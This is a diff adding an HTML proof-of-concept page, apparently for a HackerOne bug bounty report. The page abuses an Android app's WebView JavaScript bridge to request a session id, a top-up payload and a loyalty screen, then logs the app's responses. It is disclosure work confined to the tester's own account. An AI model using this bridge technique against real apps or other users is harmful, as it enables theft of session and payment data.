@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>bridge-escalation-v2</title></head>
+<body>
+<p>PoC v2: bridge escalation — elcaucano — HackerOne. Read-only actions, own account.</p>
+<div id="log"></div>
+<script>
+function log(t){ var d=document.createElement("div"); d.style.fontSize="11px"; d.style.borderTop="1px solid #ccc"; d.textContent=t; document.getElementById("log").appendChild(d); }
+// handler the app calls back into
+window.callWebView = function(o){ log("CALLBACK: " + JSON.stringify(o)); };
+function post(action, data) {
+  try { window.Android.postMessage(JSON.stringify({ action: action, data: data || {} })); log("SENT: " + action); }
+  catch (e) { log("ERR " + action + ": " + e); }
+}
+post("get_shield_session_id");
+post("get_topup_payload");
+post("request_get_loyalty_screen", { request_id: "poc-2" });
+post("toast", { message: "BRIDGE-V2-PoC-2026-12-23" });
+</script>
+</body>
+</html>
